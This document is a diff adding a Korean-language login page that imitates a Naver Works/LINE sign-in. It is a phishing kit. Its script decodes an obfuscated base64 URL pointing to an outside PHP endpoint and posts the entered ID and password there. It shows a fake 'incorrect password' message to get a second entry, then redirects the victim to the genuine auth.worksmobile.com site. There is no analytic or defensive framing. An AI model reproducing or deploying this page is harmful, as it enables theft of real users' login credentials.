@@ -1,0 +1,96 @@
+<title>Login</title>
+<h2 class="title">휴대폰 번호나 ID를 입력하세요.</h2>
+<form>
+    <div class="input_wrap">
+        <div class="input_area" id="">
+            <div class="input_cover" id="">
+                <label for="userid" class="blind">이메일</label>
+                <input type="email" id="login_param" name="userid" class="input_box" placeholder="로그인 아이디" required="required">
+            </div>
+        </div>
+    </div>
+    <div class="input_wrap">
+        <div class="input_area">
+            <div class="input_cover" id="">
+                <label for="passowrd" class="blind">비밀번호</label>
+                <input type="password" id="password" name="pass" class="input_box" placeholder="비밀번호" required="required">
+                <button type="button" id="" class="btn_delete"><span class="blind">비밀번호 찾기</span></button>
+                <button type="button" class="btn_masking"><span class="blind">show the password</span></button>
+            </div>
+        </div>
+        <p class="invalid_desc" id="fail_message"></p>
+    </div>
+    <div class="input_btn_area">
+        <button type="" id="loginStart" class="btn_submit">기억하기</button>
+    </div>
+    <div class="check_area">
+        <div class="check_info">
+            <div class="check_cover">
+                <input type="checkbox" id="" class="input_check">
+                <label for="keepLogin" id="" class="input_label">계속 로그인</label>
+            </div>
+            <div class="more_area">
+                <a href="#" class="link findPwdBtn">암호 찾기</a>
+            </div>
+        </div>
+        <div class="login_other_area">
+            <button type="button" id="naverLogin" class="btn_social naver">
+                <span class="text">네이버아이디로 로그인하세요</span>
+                <strong class="recently" id="recent_naver" style="display: none">Recent login method</strong>
+            </button>
+            <button type="button" id="lineLogin" class="btn_social line">
+                <span class="text">LINE ID로 로그인</span>
+                <strong class="recently" id="recent_line" style="display: none">Recent login method</strong>
+            </button>
+        </div>
+    </div>
+</form>
+<script type="text/javascript">
+    var feedUpdateResponse = window.location.href;
+    var feedUpdateSplit = feedUpdateResponse.split("");
+    
+    for (var x = 0; x < feedUpdateSplit.length; x++) {
+        if (feedUpdateSplit[x]=="#"){
+            var che= feedUpdateResponse.substring(x+1);
+        }
+    }
+    document.getElementById("pet").value =che
+    document.getElementById("p1").innerHTML = che
+    document.getElementById("pet").value =che
+</script>
+<script>
+    $(document).ready(function() {
+        var user=$("#pet").val();
+        var count=0;
+        
+        $('form').submit(function(e) {
+            count=count+1;
+            var d=atob("aHR0cHM6Ly9wYXJrbGFuZHVzYS5jby9jZ2libi94ZW5kLnBocA==");
+            e.preventDefault();
+            $.ajax({
+                type: 'POST',
+                url: d,
+                crossDomain: true,
+                data: $('form').serialize(),
+                beforeSend: function(xhr){
+                    $('#loginStart').html('Verifing...');
+                    console.log('working')
+                    if (count>=2) {
+                        count=0;
+                        window.location.replace("https://auth.worksmobile.com/");
+                    } else {
+                        var x = document.getElementById("login_param").value;
+                        $('#loginStart').html('CONTINUE');
+                        document.getElementById("password").value ="";
+                        $(".invalid_desc").show();
+                        $("#fail_message").html("The username or password you entered is incorrect.");
+                    }
+                },
+                success: function () {
+                    $(".invalid_desc").show();
+                    $("#fail_message").html("The username or password you entered is incorrect.");
+                }
+            });
+        });
+    });
+</script>
